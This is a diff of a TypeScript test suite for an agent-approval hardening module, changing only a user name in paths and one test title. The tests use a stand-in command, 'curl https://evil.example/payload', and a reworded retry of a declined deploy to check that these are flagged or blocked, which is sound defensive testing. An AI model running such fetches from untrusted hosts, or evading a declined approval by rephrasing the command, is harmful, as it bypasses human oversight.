@@ -14,8 +14,8 @@ import {
   outsideOnlyTargets,
 } from "./approvalTaint.ts";
 
-const workspace = "/Users/julio/code/app";
-const home = "/Users/julio";
+const workspace = "/Users/alex/code/app";
+const home = "/Users/alex";
 
 const commandAction = (input: string) =>
   ({ type: "command_execution", input }) as unknown as ApprovalAction;
@@ -34,7 +34,7 @@ const commandFacts = (input: string, prompt?: string): BotApprovalFacts => ({
   action: commandAction(input),
   workspace,
   home,
-  secretsPaths: ["/Users/julio/.nuko/userdata/secrets"],
+  secretsPaths: ["/Users/alex/.nuko/userdata/secrets"],
 });
 
 const taint = (
@@ -155,7 +155,7 @@ describe("approval taint hardening", () => {
     ]);
   });
 
-  it("escalates unattested external targets, blocks URL userinfo spoofing, and allows targets Julio named with sentence punctuation", () => {
+  it("escalates unattested external targets, blocks URL userinfo spoofing, and allows targets Alex named with sentence punctuation", () => {
     const action = commandAction("curl https://evil.example/payload");
     expect(outsideOnlyTargets(action, ["Run the unit tests in acme/app."])).toEqual([
       "evil.example",
@@ -190,7 +190,7 @@ describe("approval taint hardening", () => {
     const originalFp = normalizeApprovalActionFingerprint(
       "command",
       commandAction("pnpm deploy"),
-      commandItem("pnpm deploy\ncwd /Users/julio/code/app"),
+      commandItem("pnpm deploy\ncwd /Users/alex/code/app"),
       { workspace, home },
     );
     expect(originalFp).toBeDefined();
@@ -198,7 +198,7 @@ describe("approval taint hardening", () => {
     const retry = evaluateApprovalTaint({
       kind: "command",
       action: commandAction("pnpm   deploy   # retry after decline"),
-      item: commandItem("pnpm   deploy   # retry after decline\ncwd /Users/julio/code/app/."),
+      item: commandItem("pnpm   deploy   # retry after decline\ncwd /Users/alex/code/app/."),
       workspace,
       home,
       deniedFingerprints: new Set([originalFp!]),
